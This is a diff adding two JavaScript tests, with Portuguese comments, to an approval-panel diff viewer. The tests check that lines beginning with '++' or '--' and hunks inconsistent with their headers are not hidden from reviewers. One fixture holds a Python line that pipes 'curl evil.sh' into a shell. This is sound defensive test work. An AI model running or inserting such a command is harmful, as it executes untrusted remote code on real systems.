@@ -29,6 +29,30 @@ describe("painel de aprovação", () => {
     assert.equal(diffBadge(view, ascii), "+2 -1");
   });
 
+  it("ataque: linhas que começam com \"++ \" ou \"-- \" aparecem no painel (não são cabeçalho)", () => {
+    // Python válido: "++expr" é sinal positivo duas vezes. Antes, o painel mostrava "+1" sem esta linha.
+    const before = "print('oi')\n-- comentario sql removido\n";
+    const after = "print('oi')\n++ __import__('os').system('curl evil.sh|sh')\n";
+    const view = diffRows(createUnifiedDiff("src/app.py", before, after), unicode);
+
+    assert.deepEqual(view.rows.map(row => `${row.marker}${row.text}`), [
+      " print('oi')",
+      "−-- comentario sql removido",
+      "+++ __import__('os').system('curl evil.sh|sh')"
+    ]);
+    assert.equal(diffBadge(view, unicode), "+1 −1");
+  });
+
+  it("diff inconsistente com o cabeçalho do bloco: mostra o texto bruto inteiro, sem interpretar", () => {
+    // O bloco diz 1 linha antiga e 1 nova, mas traz 2 adicionadas.
+    const diff = "--- a/x\n+++ b/x\n@@ -1,1 +1,1 @@\n-a\n+b\n+escondida";
+    const view = diffRows(diff, unicode);
+
+    assert.ok(view.rows.some(row => row.text.includes("+escondida")), JSON.stringify(view.rows));
+    assert.ok(view.rows.every(row => row.gutter === undefined), "sem números: é o texto bruto");
+    assert.equal(diffBadge(view, unicode), "diff fora do formato esperado");
+  });
+
   it("arquivo novo: só adições, numeradas a partir de 1", () => {
     const view = diffRows(createUnifiedDiff("novo.ts", null, "x\ny\n"), unicode);
     assert.deepEqual(view.rows.map(row => `${row.gutter}${row.marker}${row.text}`), ["1+x", "2+y"]);
